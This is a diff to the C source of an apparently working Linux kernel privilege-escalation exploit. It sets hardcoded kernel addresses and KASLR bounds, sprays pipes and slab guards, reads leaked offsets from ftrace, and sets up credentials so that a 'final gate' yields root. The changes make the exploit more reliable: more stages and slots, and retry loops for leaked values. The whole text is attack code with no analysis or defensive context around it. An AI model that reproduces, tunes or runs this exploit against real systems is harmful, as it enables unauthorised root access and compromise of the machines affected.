@@ -1162,7 +1162,7 @@ safe_round_done:
 #define DISTINCT_ANON_PIPE_BUF_OPS UINT64_C(0xffffffc0813b56d0)
 #define DISTINCT_KASLR_ALIGN UINT64_C(0x200000)
 #define DISTINCT_KASLR_MAX UINT64_C(0x10000000000)
-#define DISTINCT_FULL_PORT_SLOTS 13U
+#define DISTINCT_FULL_PORT_SLOTS 16U
 
 static unsigned int g_port_bias;
 
@@ -1473,7 +1473,7 @@ static unsigned int fill_pipes(int (*pipes)[2], unsigned int made)
 }
 
 #define FULL_LEAK_MAX_STAGES 8U
-#define FULL_FINAL_MAX_STAGES 5U
+#define FULL_FINAL_MAX_STAGES 8U
 #define FULL_GATE_ATTEMPTS_PER_STAGE 1U
 #define FULL_GUARD_COUNT 1648U
 #define FULL_PRE_GUARD_COUNT 1008U
@@ -2161,11 +2161,34 @@ static uint64_t p2_trace_last_u64(const char *event_tag, const char *field_name)
 static uint64_t p2_trace_pco_value(int cpu)
 {
 	char field[32];
+	unsigned int i;
+	uint64_t value;
 
-	/* Make this task issue getuid so pco records all offsets under our own TID. */
-	(void)syscall(SYS_getuid);
 	snprintf(field, sizeof(field), "o%d=", cpu);
-	return p2_trace_last_u64(": pco:", field);
+	/* ftrace publication is not guaranteed visible on the first file read.
+	 * Retrigger getuid in this task and retry for a bounded 100 ms. */
+	for (i = 0; i < 100U; i++) {
+		(void)syscall(SYS_getuid);
+		value = p2_trace_last_u64(": pco:", field);
+		if (value != 0)
+			return value;
+		usleep(1000);
+	}
+	return 0;
+}
+
+/* Keep the ring enabled while waiting briefly for a late sbr event. */
+static uint64_t p2_trace_wait_sbr_node(unsigned int timeout_ms)
+{
+	unsigned int i;
+	uint64_t value;
+	for (i = 0; i <= timeout_ms; i++) {
+		value = p2_trace_last_u64(": sbr:", "node=");
+		if (value != 0)
+			return value;
+		usleep(1000);
+	}
+	return 0;
 }
 
 static int p2_own_cred_setup(void)
@@ -3007,7 +3030,7 @@ static bool full_run_exploit_stage(struct full_exploit_stage *stage,
 		distinct_fail("final gate returned without hazardous root");
 	stage->gate = true;
 	p2_print_slabinfo("post-gate");
-	g_srf_node = p2_trace_last_u64(": sbr:", "node=");
+	g_srf_node = p2_trace_wait_sbr_node(500U);
 	g_srf_pcoff = p2_trace_pco_value(old_cpu);
 	fprintf(stderr, "SRF node=%llx pcoff=%llx cred=%llx\n",
 		(unsigned long long)g_srf_node, (unsigned long long)g_srf_pcoff,
